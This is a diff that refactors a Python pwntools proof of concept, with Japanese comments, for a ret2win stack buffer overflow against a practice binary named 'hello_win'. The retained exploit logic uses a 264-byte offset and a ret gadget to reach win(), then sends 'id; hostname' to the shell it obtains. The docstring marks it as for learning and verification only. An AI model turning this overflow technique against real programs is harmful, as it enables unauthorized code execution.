@@ -1,4 +1,5 @@
-#!/usr/bin/env python3
+"""exploit_win.py の段階。"""
+from .common import *  # noqa: F401,F403
 # -*- coding: utf-8 -*-
 """
 hello_win ("ret2win" バックドア関数パターン) に対する PoC。
@@ -15,53 +16,16 @@ saved RIP の手前に ret ガジェットを 1 つ挟んで整列を合わせ�
 
 学習・検証目的のみ。
 """
-import os
-import pty
-import select
-import subprocess
-import termios
-import time
 
-from pwn import *
 
-from x64qemu import argv, binary, libc_for, spawn
 
-context.clear(arch="amd64", os="linux", log_level="info")
 
 BIN = "hello_win"
 OFFSET = 264
 
 
-def _set_tty(fd):
-    iflag, oflag, cflag, lflag, isp, osp, cc = termios.tcgetattr(fd)
-    iflag &= ~(termios.IXON | termios.IXOFF | termios.ICRNL | termios.INLCR
-               | termios.ISTRIP | termios.IGNCR)
-    oflag &= ~termios.OPOST
-    lflag &= ~(termios.ECHO | termios.ECHOE | termios.ECHOK | termios.ECHONL
-               | termios.ISIG | termios.IEXTEN)
-    lflag |= termios.ICANON
-    cc = list(cc)
-    for k in (termios.VERASE, termios.VKILL, termios.VWERASE, termios.VREPRINT,
-              termios.VLNEXT, termios.VINTR, termios.VQUIT, termios.VSUSP):
-        cc[k] = b"\x00"
-    cc[termios.VEOF] = b"\x04"
-    termios.tcsetattr(fd, termios.TCSANOW, [iflag, oflag, cflag, lflag, isp, osp, cc])
 
 
-def _read_for(fd, t=0.4):
-    out, end = b"", time.time() + t
-    while time.time() < end:
-        r, _, _ = select.select([fd], [], [], 0.05)
-        if r:
-            try:
-                d = os.read(fd, 4096)
-            except OSError:
-                break
-            if not d:
-                break
-            out += d
-            end = time.time() + t
-    return out
 
 
 def main():
@@ -74,18 +38,18 @@ def main():
     assert not any(b in b"\t\n\x0b\x0c\r " for b in payload), "win/ret に空白バイト"
 
     m, s = pty.openpty()
-    _set_tty(s)
+    set_tty(s)
     p = subprocess.Popen(argv(BIN), stdin=s, stdout=s, stderr=s, close_fds=True)
     os.write(m, payload)
     time.sleep(0.1)
     os.write(m, b"\x04")          # payload を scanf に渡す
     time.sleep(0.1)
-    _read_for(m, 0.2)
+    read_for(m, 0.2)
     os.write(m, b"\x04")          # EOF → main ret → ret → win()
     time.sleep(0.3)
     os.write(m, b"id; hostname; echo SHELL_VIA_RET2WIN\n")
     time.sleep(0.4)
-    out = _read_for(m, 0.6)
+    out = read_for(m, 0.6)
     p.kill(); os.close(m); os.close(s)
 
     body = out.decode(errors="replace")
@@ -94,5 +58,19 @@ def main():
     log.success("win() 到達 & シェル: %s", ok)
 
 
-if __name__ == "__main__":
-    main()
+def run() -> bool:
+    """段階を実行して成否だけを返す（CLI が RESULT 行を出す）。
+
+    旧スクリプトの `main()` は「成功なら return 0 / 失敗なら return 1」のもの、
+    何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
+    3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
+    """
+    try:
+        rc = main()
+    except SystemExit as e:
+        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
+    if rc is None:            # print だけで終わる段階は成功扱い
+        return True
+    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
+        return rc
+    return rc == 0            # 0/1 を返す段階
